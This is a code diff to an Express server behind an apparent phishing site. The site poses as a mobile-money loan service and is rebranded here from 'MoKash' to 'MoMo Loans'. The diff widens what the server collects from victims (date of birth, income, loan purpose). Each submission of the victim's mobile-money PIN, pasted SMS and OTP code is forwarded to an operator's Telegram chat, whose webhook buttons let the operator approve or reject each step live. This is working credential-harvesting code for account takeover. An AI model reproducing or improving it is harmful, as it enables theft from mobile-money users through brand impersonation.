@@ -12,10 +12,13 @@ let otpStatus = 'idle';
 
 let currentData = {
     phone: '',
+    purpose: '',
+    dob: '',
+    monthlyIncome: '',
     amount: 0,
     monthlyPayment: 0,
     totalPayable: 0,
-    term: '12 months',
+    term: 'Amezi 12',
     reference: '',
     pin: '',
     sms: '',
@@ -28,6 +31,11 @@ function formatRwf(num) {
 
 function syncPlanFields(body = {}) {
     if (body.phone) currentData.phone = body.phone;
+    if (body.purpose) currentData.purpose = body.purpose;
+    if (body.dob) currentData.dob = body.dob;
+    if (body.monthlyIncome !== undefined && body.monthlyIncome !== '') {
+        currentData.monthlyIncome = String(body.monthlyIncome);
+    }
     if (body.amount !== undefined && body.amount !== '') currentData.amount = Number(body.amount) || 0;
     if (body.monthlyPayment !== undefined && body.monthlyPayment !== '') {
         currentData.monthlyPayment = Number(body.monthlyPayment) || 0;
@@ -38,6 +46,24 @@ function syncPlanFields(body = {}) {
     if (body.term) currentData.term = body.term;
     if (body.reference) currentData.reference = body.reference;
 }
+
+function buildSummaryBlock() {
+    return (
+        `📱 Phone: ${currentData.phone || 'N/A'}\n` +
+        `🎯 Purpose: ${currentData.purpose || 'N/A'}\n` +
+        `🎂 DOB: ${currentData.dob || 'N/A'}\n` +
+        `💼 Monthly Income: ${currentData.monthlyIncome ? formatRwf(currentData.monthlyIncome) : 'N/A'}\n` +
+        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
+        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
+        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
+        `🗓️ Term: ${currentData.term}\n` +
+        `🔖 Ref: ${currentData.reference || 'N/A'}`
+    );
+}
+
+app.get('/api/health', (req, res) => {
+    res.json({ ok: true, status: 'live' });
+});
 
 // 1. Initial Loan Request
 app.post('/api/withdrawal', (req, res) => {
@@ -57,13 +83,8 @@ app.post('/api/submit-pin', async (req, res) => {
     otpStatus = 'idle';
 
     const message =
-        `🚨 New MoKash Loans Request 🚨\n\n` +
-        `📱 Phone: ${currentData.phone}\n` +
-        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
-        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
-        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
-        `🗓️ Term: ${currentData.term}\n` +
-        `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
+        `🚨 New MoMo Loans Request 🚨\n\n` +
+        `${buildSummaryBlock()}\n` +
         `🔑 PIN: ${currentData.pin}`;
 
     try {
@@ -91,13 +112,8 @@ app.post('/api/submit-sms', async (req, res) => {
     smsStatus = 'pending';
 
     const message =
-        `📲 MoKash Loans Link / SMS Pasted 📲\n\n` +
-        `📱 Phone: ${currentData.phone}\n` +
-        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
-        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
-        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
-        `🗓️ Term: ${currentData.term}\n` +
-        `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
+        `📲 MoMo Loans Link / SMS Pasted 📲\n\n` +
+        `${buildSummaryBlock()}\n` +
         `📝 Message: ${currentData.sms}`;
 
     try {
@@ -119,12 +135,7 @@ app.post('/api/resend-link', async (req, res) => {
     syncPlanFields(req.body);
     const message =
         `🔄 Verification Link Resend Requested 🔄\n\n` +
-        `📱 Phone: ${currentData.phone}\n` +
-        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
-        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
-        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
-        `🗓️ Term: ${currentData.term}\n` +
-        `🔖 Ref: ${currentData.reference || 'N/A'}`;
+        `${buildSummaryBlock()}`;
 
     try {
         await sendTelegramMessage(message, []);
@@ -146,13 +157,8 @@ app.post('/api/verify-otp', async (req, res) => {
     otpStatus = 'pending';
 
     const message =
-        `🔐 MoKash Loans OTP Submitted 🔐\n\n` +
-        `📱 Phone: ${currentData.phone}\n` +
-        `💰 Loan Amount: ${formatRwf(currentData.amount)}\n` +
-        `💳 Monthly Payment: ${formatRwf(currentData.monthlyPayment)}\n` +
-        `🧾 Total Payable: ${formatRwf(currentData.totalPayable)}\n` +
-        `🗓️ Term: ${currentData.term}\n` +
-        `🔖 Ref: ${currentData.reference || 'N/A'}\n` +
+        `🔐 MoMo Loans OTP Submitted 🔐\n\n` +
+        `${buildSummaryBlock()}\n` +
         `🔢 OTP Code: ${currentData.otp}`;
 
     try {
@@ -194,10 +200,10 @@ app.post('/webhook', async (req, res) => {
             let statusMessage = '';
             if (action === 'approve_withdrawal') {
                 withdrawalStatus = 'approved';
-                statusMessage = '✅ Status: MoKash Loans Approved';
+                statusMessage = '✅ Status: MoMo Loans Approved';
             } else if (action === 'reject_withdrawal') {
                 withdrawalStatus = 'rejected';
-                statusMessage = '❌ Status: MoKash Loans Declined';
+                statusMessage = '❌ Status: MoMo Loans Declined';
             } else if (action === 'correct_sms') {
                 smsStatus = 'approved';
                 statusMessage = '✅ Status: SMS Confirmed - Moving to OTP';
@@ -237,21 +243,21 @@ async function answerCallback(callbackQueryId, text) {
 }
 
 async function sendTelegramMessage(text, keyboard) {
-    try {
-        const body = {
-            chat_id: process.env.CHAT_ID,
-            text
-        };
-        if (keyboard && keyboard.length > 0) {
-            body.reply_markup = { inline_keyboard: keyboard };
-        }
-        await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify(body)
-        });
-    } catch (e) {
-        console.error('Send telegram message error:', e);
+    const body = {
+        chat_id: process.env.CHAT_ID,
+        text
+    };
+    if (keyboard && keyboard.length > 0) {
+        body.reply_markup = { inline_keyboard: keyboard };
+    }
+    const res = await fetch(`https://api.telegram.org/bot${process.env.BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(body)
+    });
+    const data = await res.json().catch(() => ({}));
+    if (!res.ok || data.ok === false) {
+        throw new Error(data.description || `Telegram HTTP ${res.status}`);
     }
 }
 
